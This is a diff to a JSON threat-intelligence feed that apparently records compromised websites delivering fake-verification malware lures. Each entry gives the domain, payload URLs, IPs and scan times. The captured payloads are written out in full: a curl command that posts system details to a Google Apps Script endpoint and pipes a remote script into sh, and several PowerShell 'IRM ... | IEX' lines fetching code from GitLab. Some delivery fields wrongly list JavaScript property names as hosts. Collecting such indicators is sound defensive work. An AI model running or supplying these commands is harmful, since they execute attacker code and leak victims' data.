@@ -1,5 +1,105 @@
 [
   {
+    "UrlDomain": "saechurch.org",
+    "DeliveryUrl": [
+      "codes-veri.beer",
+      "script.google.com",
+      "softify.lat",
+      "stella.grihemiaziarirubiav.com",
+      "modalelement.classlist.remove",
+      "spinnerelement.style.display",
+      "checkmarkelement.style.display",
+      "docelement.style.overflow",
+      "docelement.style.overscrollbehavior",
+      "docbody.style.overflow",
+      "docbody.style.overscrollbehavior",
+      "window.location.href",
+      "array.prototype.slice",
+      "buttonelement.innerhtml.indexof",
+      "buttonelement.innerhtml.split",
+      "plusspan.style.csstext",
+      "buttonelement.parentnode.replacechild",
+      "animationstep.key.classlist",
+      "checkboxbutton.style.display"
+    ],
+    "PayloadUrl": [
+      "https://softify.lat/u/8ecec3ba",
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/w/8ecec3ba"
+    ],
+    "IP": [
+      "192.124.249.134"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=877205a1-5dda-4aae-be42-c3c5e11eccd6&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fsaechurch[.]org%2F&os=Linux%20x86_64&lastVisitAt=2026-11-30T01%3A57%3A22.713Z&lastShellAt=2026-11-30T01%3A57%3A22.713Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/u/8ecec3ba"
+    ],
+    "ReportId": "cmx2md7ff0ojk0omlwfract6p",
+    "ScannedAt": "2026-11-30T01:58:47.061000+00:00"
+  },
+  {
+    "UrlDomain": "rssradio.fr",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "185.125.27.103"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx2lwezu0ngg0oml27woz4b7",
+    "ScannedAt": "2026-11-30T01:45:43.727000+00:00"
+  },
+  {
+    "UrlDomain": "kiare.com.br",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "191.6.210.199"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx2ltv3l0ncd0omlsakw4sgm",
+    "ScannedAt": "2026-11-30T01:43:44.612000+00:00"
+  },
+  {
+    "UrlDomain": "www.dservice.be",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "78.24.120.90"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx2lspd40n7t0omlnap8j912",
+    "ScannedAt": "2026-11-30T01:42:50.558000+00:00"
+  },
+  {
     "UrlDomain": "www.belloverde.it",
     "DeliveryUrl": [
       "fauilinga.icu"
@@ -9712,25 +9812,5 @@
     ],
     "ReportId": "cmwodzfal1z0v0omlds2tteaj",
     "ScannedAt": "2026-11-20T02:55:20.673000+00:00"
-  },
-  {
-    "UrlDomain": "thelilypadlearningcenter.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "72.167.68.110"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/dsy648ajd6ff/01a1e287-8de7-700c-802a-969604d519c9/-/raw/main/01a1e287-8de7-700c-802a-9696051416d5 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/dsy648ajd6ff/01a1e287-8de7-700c-802a-969604d519c9/-/raw/main/01a1e287-8de7-700c-802a-9696051416d5"
-    ],
-    "ReportId": "cmwobzc2a1yzx0oml26ze35ud",
-    "ScannedAt": "2026-11-20T01:59:17.278000+00:00"
   }
 ]
